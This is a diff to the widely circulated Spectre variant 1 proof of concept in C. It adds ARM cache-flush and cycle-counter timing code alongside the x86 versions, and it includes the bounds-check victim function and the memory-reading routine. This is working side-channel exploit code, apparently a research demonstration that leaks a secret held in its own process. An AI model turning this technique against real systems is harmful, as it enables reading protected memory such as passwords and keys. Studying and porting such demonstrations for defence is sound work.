@@ -1,11 +1,13 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <stdint.h>
+#ifdef __x86_64__
 #ifdef _MSC_VER
 #include <intrin.h> /* for rdtscp and clflush */
 #pragma optimize("gt",on)
 #else
 #include <x86intrin.h> /* for rdtscp and clflush */
+#endif
 #endif
 
 /********************************************************************
@@ -38,16 +40,30 @@ char * secret = "The Magic Words are Squeamish Ossifrage.";
 
 uint8_t temp = 0; /* Used so compiler won’t optimize out victim_function() */
 
+#pragma GCC push_options
+#pragma GCC optimize ("O2")
 void victim_function(size_t x) {
   if (x < array1_size) {
     temp &= array2[array1[x] * 512];
   }
 }
+#pragma GCC pop_options
 
+#ifdef __x86_64__
 static inline void flush(void *addr) {
     _mm_clflush(addr);
 }
+#elif defined __arm__
+static inline void flush(void *addr) {
+#define CACHE_LINE_SIZE 32
+    uint32_t s, e;
+    s = ((uintptr_t) addr) & ~(CACHE_LINE_SIZE - 1);
+    e = s + CACHE_LINE_SIZE - 4;
+    __builtin___clear_cache ((void *)s, (void*)e);
+}
+#endif
 
+#ifdef __x86_64__
 static inline uint64_t timed_read(volatile uint8_t *addr) {
     register uint64_t time1, time2;
     int junk = 0;
@@ -58,12 +74,23 @@ static inline uint64_t timed_read(volatile uint8_t *addr) {
 
     return time2;
 }
+#elif defined __arm__
+/* Cortex A9 PMU counter */
+static inline uint64_t timed_read(volatile uint8_t *addr) {
+    register uint32_t time;
+    int junk = 0;
+
+    asm volatile ("mcr p15, 0, %0, c9, c13, 0" :: "r"(0));
+    junk = * addr; /* MEMORY ACCESS TO TIME */
+    asm volatile ("mrc p15, 0, %0, c9, c13, 0" : "=r"(time));
+    return (uint64_t) time;
+}
+#endif
 
 /********************************************************************
 Analysis code
 ********************************************************************/
 #define CACHE_HIT_THRESHOLD 80 /* assume cache hit if time <= threshold */
-
 /* Report best guess in value[0] and runner-up in value[1] */
 void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
   static int results[256];
